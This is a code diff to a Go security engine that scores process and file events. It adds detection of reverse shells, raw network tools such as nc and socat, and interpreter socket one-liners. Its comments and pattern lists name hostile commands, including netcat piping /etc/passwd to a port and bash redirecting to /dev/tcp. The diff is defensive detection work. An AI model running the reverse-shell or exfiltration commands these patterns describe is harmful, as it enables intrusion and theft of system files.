@@ -179,10 +179,25 @@ func (e *Engine) Calculate(event *collector.SecurityEvent, class validator.Class
 	}
 }
 
-// severityScoreLocked maps event binary/arguments to a severity value.
+// severityScoreLocked maps an event to a severity value.
+//
+// Kprobe/file events describe a file operation, not a process start, so only
+// the file rules apply to them. Process rules (shells, curl, nc, ...) apply to
+// execve events only; otherwise every file event emitted by a long-running
+// shell would be scored as a fresh shell spawn.
 func (e *Engine) severityScoreLocked(event *collector.SecurityEvent) float64 {
+	if event.EventType == collector.EventTypeKprobe || event.EventType == collector.EventTypeFileAccess {
+		if event.FileWrite && strings.HasPrefix(event.FilePath, "/etc/") {
+			if v, ok := e.policy.SeverityScores["file_write_etc"]; ok {
+				return v
+			}
+		}
+		return e.policy.SeverityScores["default"]
+	}
+
 	bin := strings.ToLower(event.Binary)
 	args := strings.ToLower(event.Arguments)
+	base := filepath.Base(bin)
 
 	// Check reverse shell indicators first (highest severity).
 	if isReverseShell(bin, args) {
@@ -190,19 +205,15 @@ func (e *Engine) severityScoreLocked(event *collector.SecurityEvent) float64 {
 			return v
 		}
 	}
-	// Match binary name against known severity entries.
 	checks := []struct {
-		key  string
+		key   string
 		match func() bool
 	}{
-		{"chmod_suid", func() bool { return strings.Contains(bin, "chmod") && strings.Contains(args, "+s") }},
-		{"curl_download", func() bool { return strings.Contains(bin, "curl") || strings.Contains(bin, "wget") }},
-		{"bash_spawn", func() bool { return isSuspiciousShell(bin) }},
-		{"nmap_scan", func() bool { return strings.Contains(bin, "nmap") }},
-		{"file_write_etc", func() bool {
-			return (event.EventType == collector.EventTypeKprobe || event.EventType == collector.EventTypeFileAccess) &&
-				strings.Contains(args, "/etc/")
-		}},
+		{"chmod_suid", func() bool { return base == "chmod" && strings.Contains(args, "+s") }},
+		{"curl_download", func() bool { return base == "curl" || base == "wget" }},
+		{"network_tool", func() bool { return isNetworkTool(base) }},
+		{"bash_spawn", func() bool { return isSuspiciousShell(bin, args) }},
+		{"nmap_scan", func() bool { return base == "nmap" || base == "masscan" }},
 	}
 	for _, c := range checks {
 		if c.match() {
@@ -214,28 +225,83 @@ func (e *Engine) severityScoreLocked(event *collector.SecurityEvent) float64 {
 	return e.policy.SeverityScores["default"]
 }
 
-func isReverseShell(bin, args string) bool {
-	// Match exact binary names or path suffixes to avoid false positives on
-	// binaries like "encryptor", "sync_tool", or "fence" that contain "nc" as a
-	// substring. Only match: nc, ncat, netcat.
-	binBase := filepath.Base(bin)
-	if binBase == "nc" || binBase == "ncat" || binBase == "netcat" {
-		if strings.Contains(args, "-e") || strings.Contains(args, "-c") {
-			return true
-		}
-	}
-	// bash -i >& /dev/tcp/...
-	if isSuspiciousShell(bin) && strings.Contains(args, "/dev/tcp") {
+// isNetworkTool reports raw socket tools that ship data to an arbitrary
+// host:port. "nc host 4444 < /etc/passwd" needs no -e flag to exfiltrate.
+func isNetworkTool(base string) bool {
+	switch base {
+	case "nc", "ncat", "netcat", "socat", "telnet":
 		return true
 	}
 	return false
 }
 
-func isSuspiciousShell(bin string) bool {
-	for _, s := range []string{"bash", "sh", "dash", "zsh", "ksh", "csh"} {
-		if strings.HasSuffix(bin, "/"+s) || bin == s {
+func isReverseShell(bin, args string) bool {
+	base := filepath.Base(bin)
+	tokens := strings.Fields(args)
+	switch base {
+	case "nc", "ncat", "netcat":
+		// -e/-c (or --exec, --sh-exec, --lua-exec) hand the socket to a program.
+		for _, t := range tokens {
+			switch t {
+			case "--exec", "--sh-exec", "--lua-exec":
+				return true
+			}
+			if strings.HasPrefix(t, "-") && !strings.HasPrefix(t, "--") &&
+				strings.ContainsAny(t[1:], "ec") {
+				return true
+			}
+		}
+	case "socat":
+		if strings.Contains(args, "exec:") || strings.Contains(args, "system:") {
 			return true
 		}
+	}
+	// bash -i >& /dev/tcp/...
+	if isSuspiciousShell(bin, args) && strings.Contains(args, "/dev/tcp") {
+		return true
+	}
+	return isInterpreterReverseShell(base, tokens, args)
+}
+
+// isInterpreterReverseShell matches one-liners such as
+// python -c 'import socket,...', perl -e 'use Socket;...', php -r '$s=fsockopen(...)'.
+// It requires an inline-code flag so scripts that merely have "socket" in
+// their file name are not matched.
+func isInterpreterReverseShell(base string, tokens []string, args string) bool {
+	interpreter := strings.HasPrefix(base, "python") || strings.HasPrefix(base, "perl") ||
+		strings.HasPrefix(base, "ruby") || strings.HasPrefix(base, "php") ||
+		base == "node" || base == "nodejs" || strings.HasPrefix(base, "lua")
+	if !interpreter {
+		return false
+	}
+	inline := false
+	for _, t := range tokens {
+		if t == "-c" || t == "-e" || t == "-r" || t == "-rsocket" {
+			inline = true
+			break
+		}
+	}
+	if !inline {
+		return false
+	}
+	for _, ind := range []string{"socket", "fsockopen", "/dev/tcp", "pty.spawn", "child_process"} {
+		if strings.Contains(args, ind) {
+			return true
+		}
+	}
+	return false
+}
+
+// isSuspiciousShell reports interactive shells, including busybox ash and
+// "busybox sh" invocations common in Alpine-based images.
+func isSuspiciousShell(bin, args string) bool {
+	base := filepath.Base(bin)
+	switch base {
+	case "bash", "sh", "ash", "dash", "zsh", "ksh", "csh", "tcsh", "mksh":
+		return true
+	case "busybox":
+		first, _, _ := strings.Cut(strings.TrimSpace(args), " ")
+		return first == "sh" || first == "ash"
 	}
 	return false
 }
